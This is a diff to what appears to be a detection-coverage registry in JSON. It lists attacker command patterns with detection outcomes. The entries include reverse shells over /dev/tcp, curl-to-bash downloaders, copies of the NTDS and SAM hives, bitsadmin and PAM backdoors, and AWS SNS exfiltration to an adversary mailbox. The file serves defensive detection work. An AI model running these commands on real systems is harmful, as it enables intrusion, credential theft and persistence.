@@ -7,7 +7,7 @@
   "hearth": "76a97deda65e483e3cf381825dc776bcd854cc0c"
  },
  "entries": {
-  "command:* -package http:\\\\binclloudapp.com\\temp\\..\\validationid\\..\\* /q": {
+  "command:* -package http:\\binclloudapp.com\\temp\\..\\validationid\\..\\* /q": {
    "firstReported": "2026-02-16",
    "outcome": "fires",
    "since": "2026-12-22",
@@ -31,7 +31,7 @@
    "since": "2026-12-22",
    "history": []
   },
-  "command:7za a [*].local.7z \\c:\\\\programdata\\\\[*].local\\\\\\": {
+  "command:7za a [*].local.7z c:\\programdata\\\\[*].local\\\\": {
    "firstReported": "2025-02-13",
    "outcome": "inconclusive",
    "since": "2026-12-22",
@@ -301,45 +301,15 @@
    "since": "2026-12-22",
    "history": []
   },
-  "command:aws sns publish --topic-arn $* --message $* --subject encoded credentials from ec2": {
-   "firstReported": "2025-03-13",
-   "outcome": "silent",
-   "since": "2026-12-22",
-   "history": []
-  },
-  "command:aws sns subscribe --topic-arn $* --protocol email --notification-endpoint adversary@protonmail.com": {
-   "firstReported": "2025-03-13",
-   "outcome": "silent",
-   "since": "2026-12-22",
-   "history": []
-  },
-  "command:aws sso login -profile $* -use-device-code otp": {
-   "firstReported": "2025-05-06",
-   "outcome": "silent",
-   "since": "2026-12-22",
-   "history": []
-  },
   "command:aws sts get-access-key-info --access-key-id asi...x6l": {
    "firstReported": "2026-04-07",
    "outcome": "inconclusive",
    "since": "2026-12-22",
    "history": []
   },
-  "command:aws sts get-session-token --serial-number $* --token-code $* --duration-seconds * --profile $* --output json": {
-   "firstReported": "2025-05-06",
-   "outcome": "silent",
-   "since": "2026-12-22",
-   "history": []
-  },
   "command:base64 -d -i 650326ac2b1100c4508b8a700b658ad7.encoded \\": {
    "firstReported": "2022-06-08",
    "outcome": "weak",
-   "since": "2026-12-22",
-   "history": []
-  },
-  "command:base64 poseidon.dylib > poseidon.b64": {
-   "firstReported": "2025-05-06",
-   "outcome": "silent",
    "since": "2026-12-22",
    "history": []
   },
@@ -361,12 +331,6 @@
    "since": "2026-12-22",
    "history": []
   },
-  "command:bash -c sh -i >& /dev/tcp/$*/$* 0>&1": {
-   "firstReported": "2024-08-30",
-   "outcome": "weak",
-   "since": "2026-12-22",
-   "history": []
-  },
   "command:bash -i >& /dev/tcp/[ip]/* 0>&1": {
    "firstReported": "2026-10-15",
    "outcome": "weak",
@@ -381,12 +345,6 @@
   },
   "command:bash f8x -viper": {
    "firstReported": "2024-10-28",
-   "outcome": "silent",
-   "since": "2026-12-22",
-   "history": []
-  },
-  "command:bash or dash or sh or tcsh or csh or zsh or ksh or": {
-   "firstReported": "2026-04-01",
    "outcome": "silent",
    "since": "2026-12-22",
    "history": []
@@ -421,30 +379,6 @@
    "since": "2026-12-22",
    "history": []
   },
-  "command:bitsadmin /addfile backdoor %comspec% %temp%\\cmd.exe": {
-   "firstReported": "2022-06-21",
-   "outcome": "fires",
-   "since": "2026-12-22",
-   "history": []
-  },
-  "command:bitsadmin /create backdoor": {
-   "firstReported": "2022-06-21",
-   "outcome": "silent",
-   "since": "2026-12-22",
-   "history": []
-  },
-  "command:bitsadmin /resume backdoor": {
-   "firstReported": "2022-06-21",
-   "outcome": "silent",
-   "since": "2026-12-22",
-   "history": []
-  },
-  "command:bitsadmin /setnotifycmdline backdoor regsvr32.exe /u /s /i:http* scrobj.dll": {
-   "firstReported": "2022-06-21",
-   "outcome": "fires",
-   "since": "2026-12-22",
-   "history": []
-  },
   "command:bitsadmin /transfer debjob /download /priority normal \\\\domiancontroller\\c$\\windows\\domainname.exe c:\\windows\\domainname.exe": {
    "firstReported": "2021-03-29",
    "outcome": "fires",
@@ -457,33 +391,9 @@
    "since": "2026-12-22",
    "history": []
   },
-  "command:busctl --system call": {
-   "firstReported": "2026-09-11",
-   "outcome": "silent",
-   "since": "2026-12-22",
-   "history": []
-  },
-  "command:cat *.txt | rev | base64 -d > *.bin": {
-   "firstReported": "2022-11-21",
-   "outcome": "weak",
-   "since": "2026-12-22",
-   "history": []
-  },
   "command:cat /etc/os-release": {
    "firstReported": "2026-10-20",
    "outcome": "silent",
-   "since": "2026-12-22",
-   "history": []
-  },
-  "command:cat /etc/passwd": {
-   "firstReported": "2026-03-20",
-   "outcome": "weak",
-   "since": "2026-12-22",
-   "history": []
-  },
-  "command:cat /etc/sudoers": {
-   "firstReported": "2024-04-09",
-   "outcome": "fires",
    "since": "2026-12-22",
    "history": []
   },
@@ -493,80 +403,8 @@
    "since": "2026-12-22",
    "history": []
   },
-  "command:cat <* /etc/polkit-1/localauthority/50-local.d/panix.pkla": {
-   "firstReported": "2025-02-27",
-   "outcome": "silent",
-   "since": "2026-12-22",
-   "history": []
-  },
-  "command:cat <* /run/systemd/system/generator.service": {
-   "firstReported": "2024-08-21",
-   "outcome": "silent",
-   "since": "2026-12-22",
-   "history": []
-  },
-  "command:cat <* ~/rpmbuild/specs/${package_name}.spec": {
-   "firstReported": "2025-02-11",
-   "outcome": "silent",
-   "since": "2026-12-22",
-   "history": []
-  },
-  "command:cat <* $*": {
-   "firstReported": "2025-02-27",
-   "outcome": "silent",
-   "since": "2026-12-22",
-   "history": []
-  },
-  "command:cat > memory.md": {
-   "firstReported": "2026-08-07",
-   "outcome": "silent",
-   "since": "2026-12-22",
-   "history": []
-  },
-  "command:cat dllsica.txt | base64 -d > dllsica.bin": {
-   "firstReported": "2022-11-21",
-   "outcome": "weak",
-   "since": "2026-12-22",
-   "history": []
-  },
-  "command:cat dllsica.txt | base64 -d | xxd | head": {
-   "firstReported": "2022-11-21",
-   "outcome": "weak",
-   "since": "2026-12-22",
-   "history": []
-  },
-  "command:cat ecs/cisa_sample_stix.ecs.ndjson | jq": {
-   "firstReported": "2024-02-09",
-   "outcome": "silent",
-   "since": "2026-12-22",
-   "history": []
-  },
-  "command:cat initrd.img-begin initrd.img-end > initrd.img-new": {
-   "firstReported": "2025-02-27",
-   "outcome": "silent",
-   "since": "2026-12-22",
-   "history": []
-  },
-  "command:cat payloads/scripts/hello.rb | ruby": {
-   "firstReported": "2026-09-01",
-   "outcome": "silent",
-   "since": "2026-12-22",
-   "history": []
-  },
-  "command:cat qbot.json | jq -c .[] > qbot.ndjson": {
-   "firstReported": "2022-08-22",
-   "outcome": "silent",
-   "since": "2026-12-22",
-   "history": []
-  },
   "command:certutil -addstore -f root": {
    "firstReported": "2026-08-19",
-   "outcome": "fires",
-   "since": "2026-12-22",
-   "history": []
-  },
-  "command:certutil -f -decode tmpfrckk.txt c:\\program files\\microsoft sql server\\mssql14.sqlexpress17\\mssql\\log\\tmpseevcw.exe": {
-   "firstReported": "2024-03-20",
    "outcome": "fires",
    "since": "2026-12-22",
    "history": []
@@ -580,12 +418,6 @@
   "command:certutil -f -enterprise -addstore root c:\\users\\*\\appdata\\local\\temp\\*.tmp": {
    "firstReported": "2025-07-31",
    "outcome": "fires",
-   "since": "2026-12-22",
-   "history": []
-  },
-  "command:certutil -f -urlcache -split": {
-   "firstReported": "2026-02-24",
-   "outcome": "depends",
    "since": "2026-12-22",
    "history": []
   },
@@ -643,12 +475,6 @@
    "since": "2026-12-22",
    "history": []
   },
-  "command:chmod +x ./add_enrich.sh": {
-   "firstReported": "2023-11-17",
-   "outcome": "silent",
-   "since": "2026-12-22",
-   "history": []
-  },
   "command:chmod +x /tmp/esx64": {
    "firstReported": "2026-11-13",
    "outcome": "fires",
@@ -667,18 +493,6 @@
    "since": "2026-12-22",
    "history": []
   },
-  "command:chmod +x ${deb_dir}/postinst": {
-   "firstReported": "2025-02-11",
-   "outcome": "silent",
-   "since": "2026-12-22",
-   "history": []
-  },
-  "command:chmod +x $*": {
-   "firstReported": "2025-02-27",
-   "outcome": "silent",
-   "since": "2026-12-22",
-   "history": []
-  },
   "command:chmod +x com.apple.verified": {
    "firstReported": "2026-08-06",
    "outcome": "silent",
@@ -687,24 +501,6 @@
   },
   "command:chmod 0777 /usr/share/cargo /usr/share/cargo/bin": {
    "firstReported": "2026-05-29",
-   "outcome": "silent",
-   "since": "2026-12-22",
-   "history": []
-  },
-  "command:chmod 644 $*/.ssh/authorized_keys # set file permissions to be readable by others": {
-   "firstReported": "2025-01-27",
-   "outcome": "silent",
-   "since": "2026-12-22",
-   "history": []
-  },
-  "command:chmod 700 /bin/pam_exec_backdoor.sh": {
-   "firstReported": "2025-02-11",
-   "outcome": "silent",
-   "since": "2026-12-22",
-   "history": []
-  },
-  "command:chmod 755 $*/.ssh # set directory permissions to be accessible by others": {
-   "firstReported": "2025-01-27",
    "outcome": "silent",
    "since": "2026-12-22",
    "history": []
@@ -841,12 +637,6 @@
    "since": "2026-12-22",
    "history": []
   },
-  "command:cmd /c {command}": {
-   "firstReported": "2024-05-03",
-   "outcome": "silent",
-   "since": "2026-12-22",
-   "history": []
-  },
   "command:cmd /c @pushd c:\\users\\*\\appdata\\local\\temp\\*.000": {
    "firstReported": "2025-08-14",
    "outcome": "silent",
@@ -859,12 +649,6 @@
    "since": "2026-12-22",
    "history": []
   },
-  "command:cmd /c %public%\\music\\setup.bat": {
-   "firstReported": "2025-01-27",
-   "outcome": "fires",
-   "since": "2026-12-22",
-   "history": []
-  },
   "command:cmd /c %public%\\music\\share$\\copy.bat": {
    "firstReported": "2025-01-27",
    "outcome": "fires",
@@ -874,12 +658,6 @@
   "command:cmd /c %public%\\music\\wmi.bat %public%\\music\\setup.bat %public%\\music\\copy.bat %public%\\music\\def.bat %public%\\music\\ds.exe": {
    "firstReported": "2025-01-27",
    "outcome": "fires",
-   "since": "2026-12-22",
-   "history": []
-  },
-  "command:cmd /c %temp%\\magnu.w.bat": {
-   "firstReported": "2024-04-29",
-   "outcome": "silent",
    "since": "2026-12-22",
    "history": []
   },
@@ -997,20 +775,8 @@
    "since": "2026-12-22",
    "history": []
   },
-  "command:cmd /c c:\\\\users\\\\info\\\\start.bat": {
-   "firstReported": "2021-09-13",
-   "outcome": "fires",
-   "since": "2026-12-22",
-   "history": []
-  },
   "command:cmd /c c:\\info\\start.bat": {
    "firstReported": "2021-03-08",
-   "outcome": "fires",
-   "since": "2026-12-22",
-   "history": []
-  },
-  "command:cmd /c c:\\perflogs\\434.bat": {
-   "firstReported": "2021-01-11",
    "outcome": "fires",
    "since": "2026-12-22",
    "history": []
@@ -1033,12 +799,6 @@
    "since": "2026-12-22",
    "history": []
   },
-  "command:cmd /c c:\\programdata\\plink.exe": {
-   "firstReported": "2026-12-09",
-   "outcome": "weak",
-   "since": "2026-12-22",
-   "history": []
-  },
   "command:cmd /c c:\\recovery\\adfind.exe -f objectcategory=computer -csv name cn operatingsystem * > c:\\recovery\\domain.csv": {
    "firstReported": "2021-06-20",
    "outcome": "fires",
@@ -1057,12 +817,6 @@
    "since": "2026-12-22",
    "history": []
   },
-  "command:cmd /c c:\\temp\\1.bat": {
-   "firstReported": "2025-05-27",
-   "outcome": "silent",
-   "since": "2026-12-22",
-   "history": []
-  },
   "command:cmd /c c:\\users\\*\\appdata\\local\\appclient\\update.bat": {
    "firstReported": "2026-04-30",
    "outcome": "silent",
@@ -1072,12 +826,6 @@
   "command:cmd /c c:\\users\\*\\desktop\\info\\start.bat": {
    "firstReported": "2021-01-31",
    "outcome": "fires",
-   "since": "2026-12-22",
-   "history": []
-  },
-  "command:cmd /c c:\\users\\*\\downloads\\1.bat": {
-   "firstReported": "2024-08-28",
-   "outcome": "silent",
    "since": "2026-12-22",
    "history": []
   },
@@ -1105,26 +853,14 @@
    "since": "2026-12-22",
    "history": []
   },
-  "command:cmd /c c:\\windows\\system32\\engine.exe -c \\\\iex": {
+  "command:cmd /c c:\\windows\\system32\\engine.exe -c iex": {
    "firstReported": "2020-08-20",
    "outcome": "silent",
    "since": "2026-12-22",
    "history": []
   },
-  "command:cmd /c c:\\windows\\system32\\processor.exe -c \\\\iex": {
+  "command:cmd /c c:\\windows\\system32\\processor.exe -c iex": {
    "firstReported": "2020-08-20",
-   "outcome": "silent",
-   "since": "2026-12-22",
-   "history": []
-  },
-  "command:cmd /c c:\\windows\\temp\\1.bat": {
-   "firstReported": "2023-05-22",
-   "outcome": "silent",
-   "since": "2026-12-22",
-   "history": []
-  },
-  "command:cmd /c c:\\windows\\temp\\adf\\adf.bat": {
-   "firstReported": "2021-01-31",
    "outcome": "silent",
    "since": "2026-12-22",
    "history": []
@@ -1137,12 +873,6 @@
   },
   "command:cmd /c c:\\windows\\temp\\msiinstall.exe --install c:\\windows\\temp\\anydesk --silent": {
    "firstReported": "2025-04-04",
-   "outcome": "silent",
-   "since": "2026-12-22",
-   "history": []
-  },
-  "command:cmd /c c:\\windows\\temp\\revershell.exe": {
-   "firstReported": "2026-02-24",
    "outcome": "silent",
    "since": "2026-12-22",
    "history": []
@@ -1231,12 +961,6 @@
    "since": "2026-12-22",
    "history": []
   },
-  "command:cmd /c cmd.exe /c c:/1.bat": {
-   "firstReported": "2025-07-10",
-   "outcome": "silent",
-   "since": "2026-12-22",
-   "history": []
-  },
   "command:cmd /c cool.exe * administrator -c taskkill /f /im explorer.exe": {
    "firstReported": "2022-02-21",
    "outcome": "fires",
@@ -1267,27 +991,27 @@
    "since": "2026-12-22",
    "history": []
   },
-  "command:cmd /c copy z:\\\\windows\\\\ntds\\\\ntds.dit c:\\\\programdata\\\\[*].local\\\\ntds.dit /y": {
+  "command:cmd /c copy z:\\windows\\ntds\\ntds.dit c:\\programdata\\\\[*].local\\ntds.dit /y": {
    "firstReported": "2025-02-13",
-   "outcome": "inconclusive",
+   "outcome": "fires",
    "since": "2026-12-22",
    "history": []
   },
-  "command:cmd /c copy z:\\\\windows\\\\system32\\\\config\\\\sam c:\\\\programdata\\\\[*].local\\\\sam /y": {
+  "command:cmd /c copy z:\\windows\\system32\\config\\sam c:\\programdata\\\\[*].local\\sam /y": {
    "firstReported": "2025-02-13",
-   "outcome": "inconclusive",
+   "outcome": "fires",
    "since": "2026-12-22",
    "history": []
   },
-  "command:cmd /c copy z:\\\\windows\\\\system32\\\\config\\\\security c:\\\\programdata\\\\[*].local\\\\security /y": {
+  "command:cmd /c copy z:\\windows\\system32\\config\\security c:\\programdata\\\\[*].local\\security /y": {
    "firstReported": "2025-02-13",
-   "outcome": "inconclusive",
+   "outcome": "fires",
    "since": "2026-12-22",
    "history": []
   },
-  "command:cmd /c copy z:\\\\windows\\\\system32\\\\config\\\\system c:\\\\programdata\\\\[*].local\\\\system /y": {
+  "command:cmd /c copy z:\\windows\\system32\\config\\system c:\\programdata\\\\[*].local\\system /y": {
    "firstReported": "2025-02-13",
-   "outcome": "inconclusive",
+   "outcome": "fires",
    "since": "2026-12-22",
    "history": []
   },
@@ -1305,12 +1029,6 @@
   },
   "command:cmd /c curl -t c:\\users\\*\\123.zip http* -k": {
    "firstReported": "2026-12-15",
-   "outcome": "fires",
-   "since": "2026-12-22",
-   "history": []
-  },
-  "command:cmd /c d:\\max\\eyewear.bat": {
-   "firstReported": "2023-04-03",
    "outcome": "fires",
    "since": "2026-12-22",
    "history": []
@@ -2323,12 +2041,6 @@
    "since": "2026-12-22",
    "history": []
   },
-  "command:cmd /c rem kill sql": {
-   "firstReported": "2024-09-22",
-   "outcome": "silent",
-   "since": "2026-12-22",
-   "history": []
-  },
   "command:cmd /c ren %temp%\\magni.waut.a magni.w": {
    "firstReported": "2024-04-29",
    "outcome": "routine",
@@ -2587,25 +2299,25 @@
    "since": "2026-12-22",
    "history": []
   },
-  "command:cmd /c wmic /namespace:\\\\root\\* path antispywareproduct get /value": {
+  "command:cmd /c wmic /namespace:\\root\\* path antispywareproduct get /value": {
    "firstReported": "2022-02-21",
    "outcome": "fires",
    "since": "2026-12-22",
    "history": []
   },
-  "command:cmd /c wmic /namespace:\\\\root\\* path antivirusproduct get /value": {
+  "command:cmd /c wmic /namespace:\\root\\* path antivirusproduct get /value": {
    "firstReported": "2022-02-21",
    "outcome": "fires",
    "since": "2026-12-22",
    "history": []
   },
-  "command:cmd /c wmic /namespace:\\\\root\\* path antivirusproduct get displayname,*": {
+  "command:cmd /c wmic /namespace:\\root\\* path antivirusproduct get displayname,*": {
    "firstReported": "2020-04-30",
    "outcome": "fires",
    "since": "2026-12-22",
    "history": []
   },
-  "command:cmd /c wmic /namespace:\\\\root\\* path firewallproduct get /value": {
+  "command:cmd /c wmic /namespace:\\root\\* path firewallproduct get /value": {
    "firstReported": "2022-02-21",
    "outcome": "fires",
    "since": "2026-12-22",
@@ -2671,7 +2383,7 @@
    "since": "2026-12-22",
    "history": []
   },
-  "command:cmd /c wmic.exe /node:localhost /namespace:\\\\root\\* path antivirusproduct get displayname | findstr /v /b /c:displayname || echo no antivirus installed": {
+  "command:cmd /c wmic.exe /node:localhost /namespace:\\root\\* path antivirusproduct get displayname | findstr /v /b /c:displayname || echo no antivirus installed": {
    "firstReported": "2024-05-16",
    "outcome": "fires",
    "since": "2026-12-22",
@@ -2689,13 +2401,7 @@
    "since": "2026-12-22",
    "history": []
   },
-  "command:cmd /d /s /c \\((curl -sl http* -o /tmp/x86_64;chmod 777 /tmp/x86_64;/tmp/x86_64) || (wget http* -o /tmp/x86_64;chmod 777 /tmp/x86_64;/tmp/x86_64))\\": {
-   "firstReported": "2025-12-10",
-   "outcome": "fires",
-   "since": "2026-12-22",
-   "history": []
-  },
-  "command:cmd /d /s /c \\wget http* && bash sex.sh\\": {
+  "command:cmd /d /s /c ((curl -sl http* -o /tmp/x86_64;chmod 777 /tmp/x86_64;/tmp/x86_64) || (wget http* -o /tmp/x86_64;chmod 777 /tmp/x86_64;/tmp/x86_64))": {
    "firstReported": "2025-12-10",
    "outcome": "fires",
    "since": "2026-12-22",
@@ -2752,18 +2458,6 @@
   "command:cmd /min /c ping * -n 5 -w 10 > nul & del /f /q *": {
    "firstReported": "2022-12-06",
    "outcome": "fires",
-   "since": "2026-12-22",
-   "history": []
-  },
-  "command:cmd /q /c c:\\temp\\1.bat": {
-   "firstReported": "2025-05-27",
-   "outcome": "silent",
-   "since": "2026-12-22",
-   "history": []
-  },
-  "command:cmd /q /c c:\\windows\\temp\\execute.bat &": {
-   "firstReported": "2025-11-05",
-   "outcome": "silent",
    "since": "2026-12-22",
    "history": []
   },
@@ -3121,26 +2815,14 @@
    "since": "2026-12-22",
    "history": []
   },
-  "command:conhost --headless powershell .(-join (0..16| foreach-object {[char]([int](* + *).substring($($* 3), 3) - 5)}))(get-content c:\\\\users\\\\*appdata\\\\local\\\\microsoft\\\\edp\\\\disable-netadapterpacketdirect.log -raw)": {
+  "command:conhost --headless powershell .(-join (0..16| foreach-object {[char]([int](* + *).substring($($* 3), 3) - 5)}))(get-content c:\\users\\\\*appdata\\local\\microsoft\\edp\\disable-netadapterpacketdirect.log -raw)": {
    "firstReported": "2024-07-17",
    "outcome": "fires",
    "since": "2026-12-22",
    "history": []
   },
-  "command:cp /bin/dash /usr/sbin/nologin": {
-   "firstReported": "2025-01-27",
-   "outcome": "silent",
-   "since": "2026-12-22",
-   "history": []
-  },
   "command:cp /flash/boot/loader /flash/boot/loader.bak": {
    "firstReported": "2026-12-10",
-   "outcome": "silent",
-   "since": "2026-12-22",
-   "history": []
-  },
-  "command:cp malicious_libc.so /lib/malicious/libc.so.6": {
-   "firstReported": "2025-01-27",
    "outcome": "silent",
    "since": "2026-12-22",
    "history": []
@@ -3178,24 +2860,6 @@
   "command:curl -fss -4 --connect-timeout 5 --max-time 10 -x post -h user: * -h buildid: * http*": {
    "firstReported": "2026-06-18",
    "outcome": "fires",
-   "since": "2026-12-22",
-   "history": []
-  },
-  "command:curl -fssl http* -o /tmp/k8s.py": {
-   "firstReported": "2026-03-20",
-   "outcome": "weak",
-   "since": "2026-12-22",
-   "history": []
-  },
-  "command:curl -fssl http* | bash": {
-   "firstReported": "2026-03-20",
-   "outcome": "weak",
-   "since": "2026-12-22",
-   "history": []
-  },
-  "command:curl -fssl http* | bash 2>/dev/null || true": {
-   "firstReported": "2026-03-20",
-   "outcome": "weak",
    "since": "2026-12-22",
    "history": []
   },
@@ -3262,12 +2926,6 @@
   "command:curl -l -o %localappdata%\\appclient\\111.zip http* --silent --show-error --insecure --max-time 600": {
    "firstReported": "2026-04-30",
    "outcome": "fires",
-   "since": "2026-12-22",
-   "history": []
-  },
-  "command:curl -l -u guest:guest http* | jq": {
-   "firstReported": "2023-03-01",
-   "outcome": "weak",
    "since": "2026-12-22",
    "history": []
   },
@@ -3355,12 +3013,6 @@
    "since": "2026-12-22",
    "history": []
   },
-  "command:curl -ss -o /dev/null -h authorization: bearer $* \\": {
-   "firstReported": "2026-06-19",
-   "outcome": "weak",
-   "since": "2026-12-22",
-   "history": []
-  },
   "command:curl -ssl --http1.1 --ssl-no-revoke --max-time 90 -o vclreg.exe http* <nul": {
    "firstReported": "2026-12-18",
    "outcome": "weak",
@@ -3376,24 +3028,6 @@
   "command:curl -t ... http* -k": {
    "firstReported": "2026-12-15",
    "outcome": "weak",
-   "since": "2026-12-22",
-   "history": []
-  },
-  "command:curl -u {username} -x put http*": {
-   "firstReported": "2024-02-09",
-   "outcome": "weak",
-   "since": "2026-12-22",
-   "history": []
-  },
-  "command:curl -u {username} http*": {
-   "firstReported": "2024-02-09",
-   "outcome": "weak",
-   "since": "2026-12-22",
-   "history": []
-  },
-  "command:curl -v -a ${user_agent} -o file-${ctr} -l --connect-timeout 10 ${line} 2>>log-${ctr}.txt": {
-   "firstReported": "2022-11-21",
-   "outcome": "fires",
    "since": "2026-12-22",
    "history": []
   },
@@ -3415,24 +3049,6 @@
    "since": "2026-12-22",
    "history": []
   },
-  "command:curl -x post $*/login -d user=...&password=...": {
-   "firstReported": "2026-08-07",
-   "outcome": "fires",
-   "since": "2026-12-22",
-   "history": []
-  },
-  "command:curl -x post http* -d { query: taginfo, tag: mozi, limit: 1 }": {
-   "firstReported": "2022-06-02",
-   "outcome": "fires",
-   "since": "2026-12-22",
-   "history": []
-  },
-  "command:curl -x post http* -d query=get_file&* -o *.raw": {
-   "firstReported": "2022-06-02",
-   "outcome": "fires",
-   "since": "2026-12-22",
-   "history": []
-  },
   "command:curl -x post http* -d user=...&password=...": {
    "firstReported": "2026-08-07",
    "outcome": "fires",
@@ -3442,18 +3058,6 @@
   "command:curl .../dynamic | osascript": {
    "firstReported": "2026-07-29",
    "outcome": "weak",
-   "since": "2026-12-22",
-   "history": []
-  },
-  "command:curl $*/api/summary?from=...&to=... | jq {spend}": {
-   "firstReported": "2026-08-07",
-   "outcome": "weak",
-   "since": "2026-12-22",
-   "history": []
-  },
-  "command:curl downloaded the msi to %temp%\\wupdate_224ac089.msi; guest pushed files over the screenconnect session": {
-   "firstReported": "2026-11-16",
-   "outcome": "fires",
    "since": "2026-12-22",
    "history": []
   },
@@ -3493,13 +3097,7 @@
    "since": "2026-12-22",
    "history": []
   },
-  "command:dd if=initrd.img of=initrd.img-begin count=$* bs=1 2>/dev/null || { echo error: dd failed (begin); exit 1; }": {
-   "firstReported": "2025-02-27",
-   "outcome": "silent",
-   "since": "2026-12-22",
-   "history": []
-  },
-  "command:diskshadow /s c:\\\\programdata\\\\softwaredistribution.txt": {
+  "command:diskshadow /s c:\\programdata\\softwaredistribution.txt": {
    "firstReported": "2025-02-13",
    "outcome": "fires",
    "since": "2026-12-22",
@@ -3529,162 +3127,6 @@
    "since": "2026-12-22",
    "history": []
   },
-  "command:docker build -t malicious-container -f $* . && \\": {
-   "firstReported": "2025-02-11",
-   "outcome": "silent",
-   "since": "2026-12-22",
-   "history": []
-  },
-  "command:docker build . -t blister-config-extractor": {
-   "firstReported": "2022-12-06",
-   "outcome": "silent",
-   "since": "2026-12-22",
-   "history": []
-  },
-  "command:docker build . -t bpfdoor-extractor": {
-   "firstReported": "2022-12-06",
-   "outcome": "silent",
-   "since": "2026-12-22",
-   "history": []
-  },
-  "command:docker build . -t bpfdoor-scanner": {
-   "firstReported": "2022-12-06",
-   "outcome": "silent",
-   "since": "2026-12-22",
-   "history": []
-  },
-  "command:docker build . -t cobalt-strike-extractor": {
-   "firstReported": "2022-12-06",
-   "outcome": "silent",
-   "since": "2026-12-22",
-   "history": []
-  },
-  "command:docker build . -t emotet-config-extractor": {
-   "firstReported": "2022-12-06",
-   "outcome": "silent",
-   "since": "2026-12-22",
-   "history": []
-  },
-  "command:docker build . -t icedid_loader_config_extractor": {
-   "firstReported": "2022-12-06",
-   "outcome": "silent",
-   "since": "2026-12-22",
-   "history": []
-  },
-  "command:docker build . -t netwire_loader_config_extractor": {
-   "firstReported": "2023-01-27",
-   "outcome": "silent",
-   "since": "2026-12-22",
-   "history": []
-  },
-  "command:docker build . -t parallax_loader_payload_extractor": {
-   "firstReported": "2022-12-06",
-   "outcome": "silent",
-   "since": "2026-12-22",
-   "history": []
-  },
-  "command:docker build . -t qbot-config-extractor": {
-   "firstReported": "2022-12-06",
-   "outcome": "silent",
-   "since": "2026-12-22",
-   "history": []
-  },
-  "command:docker run -d --name malicious-container --privileged --pid=host malicious-container": {
-   "firstReported": "2025-02-11",
-   "outcome": "silent",
-   "since": "2026-12-22",
-   "history": []
-  },
-  "command:docker run -i --rm -a stdin -a stdout -a stderr \\": {
-   "firstReported": "2022-12-06",
-   "outcome": "silent",
-   "since": "2026-12-22",
-   "history": []
-  },
-  "command:docker run -ti --publish 53:53/udp --rm bpfdoor-scanner:latest \\": {
-   "firstReported": "2022-12-06",
-   "outcome": "silent",
-   "since": "2026-12-22",
-   "history": []
-  },
-  "command:docker run -ti --rm -v $(pwd)/binaries:/binaries \\": {
-   "firstReported": "2022-12-06",
-   "outcome": "silent",
-   "since": "2026-12-22",
-   "history": []
-  },
-  "command:docker run -ti --rm -v $(pwd)/config.local.yml:/config.yml \\": {
-   "firstReported": "2022-12-06",
-   "outcome": "silent",
-   "since": "2026-12-22",
-   "history": []
-  },
-  "command:docker run -ti --rm -v $(pwd)/data:/data emotet-config-extractor:latest --help": {
-   "firstReported": "2022-12-06",
-   "outcome": "silent",
-   "since": "2026-12-22",
-   "history": []
-  },
-  "command:docker run -ti --rm -v $(pwd)/data:/data emotet-config-extractor:latest -d c:\\tmp\\samples": {
-   "firstReported": "2022-12-06",
-   "outcome": "silent",
-   "since": "2026-12-22",
-   "history": []
-  },
-  "command:docker run -ti --rm -v $(pwd)/data:/data icedid_loader_config_extractor:latest --help": {
-   "firstReported": "2022-12-06",
-   "outcome": "silent",
-   "since": "2026-12-22",
-   "history": []
-  },
-  "command:docker run -ti --rm -v $(pwd)/data:/data icedid_loader_config_extractor:latest -d c:\\tmp\\samples": {
-   "firstReported": "2022-12-06",
-   "outcome": "silent",
-   "since": "2026-12-22",
-   "history": []
-  },
-  "command:docker run -ti --rm -v $(pwd)/data:/data netwire_loader_config_extractor:latest --help": {
-   "firstReported": "2023-01-27",
-   "outcome": "silent",
-   "since": "2026-12-22",
-   "history": []
-  },
-  "command:docker run -ti --rm -v $(pwd)/data:/data netwire_loader_config_extractor:latest -d c:\\tmp\\samples": {
-   "firstReported": "2023-01-27",
-   "outcome": "silent",
-   "since": "2026-12-22",
-   "history": []
-  },
-  "command:docker run -ti --rm -v $(pwd)/data:/data parallax_loader_payload_extractor:latest --help": {
-   "firstReported": "2022-12-06",
-   "outcome": "silent",
-   "since": "2026-12-22",
-   "history": []
-  },
-  "command:docker run -ti --rm -v $(pwd)/data:/data parallax_loader_payload_extractor:latest -d /data -o /data": {
-   "firstReported": "2022-12-06",
-   "outcome": "silent",
-   "since": "2026-12-22",
-   "history": []
-  },
-  "command:docker run -ti --rm -v $(pwd)/data:/data qbot-config-extractor:latest -f *": {
-   "firstReported": "2022-12-06",
-   "outcome": "silent",
-   "since": "2026-12-22",
-   "history": []
-  },
-  "command:docker run -ti --rm bpfdoor-extractor:latest -h": {
-   "firstReported": "2022-12-06",
-   "outcome": "silent",
-   "since": "2026-12-22",
-   "history": []
-  },
-  "command:docker run -ti --rm bpfdoor-scanner:latest --help": {
-   "firstReported": "2022-12-06",
-   "outcome": "silent",
-   "since": "2026-12-22",
-   "history": []
-  },
   "command:dropboxupdate /installsource taggedmi": {
    "firstReported": "2024-08-28",
    "outcome": "silent",
@@ -3697,123 +3139,9 @@
    "since": "2026-12-22",
    "history": []
   },
-  "command:dscl /local/default -authonly *": {
-   "firstReported": "2026-10-12",
-   "outcome": "silent",
-   "since": "2026-12-22",
-   "history": []
-  },
   "command:dsquery group -name | dsget group -members -expand | dsget user -samid -display -email": {
    "firstReported": "2026-06-24",
    "outcome": "inconclusive",
-   "since": "2026-12-22",
-   "history": []
-  },
-  "command:echo -e #!/bin/bash\\nnohup setsid /bin/bash -c /bin/bash -i >& /dev/tcp/$*/$* 0>&1 & > /bin/pam_exec_backdoor.sh": {
-   "firstReported": "2025-02-11",
-   "outcome": "silent",
-   "since": "2026-12-22",
-   "history": []
-  },
-  "command:echo -e ${payload} > ${deb_dir}/postinst": {
-   "firstReported": "2025-02-11",
-   "outcome": "silent",
-   "since": "2026-12-22",
-   "history": []
-  },
-  "command:echo [-] target string not found in $*. modification failed.": {
-   "firstReported": "2025-02-11",
-   "outcome": "silent",
-   "since": "2026-12-22",
-   "history": []
-  },
-  "command:echo [!] backdoor already present in /etc/ld.so.preload.": {
-   "firstReported": "2025-01-27",
-   "outcome": "silent",
-   "since": "2026-12-22",
-   "history": []
-  },
-  "command:echo [*] creating backdoor init script at: $*": {
-   "firstReported": "2025-02-27",
-   "outcome": "silent",
-   "since": "2026-12-22",
-   "history": []
-  },
-  "command:echo [*] creating custom grub configuration file: $*": {
-   "firstReported": "2025-02-27",
-   "outcome": "silent",
-   "since": "2026-12-22",
-   "history": []
-  },
-  "command:echo [*] panix backdoor payload will execute after 10 seconds delay.": {
-   "firstReported": "2025-02-27",
-   "outcome": "silent",
-   "since": "2026-12-22",
-   "history": []
-  },
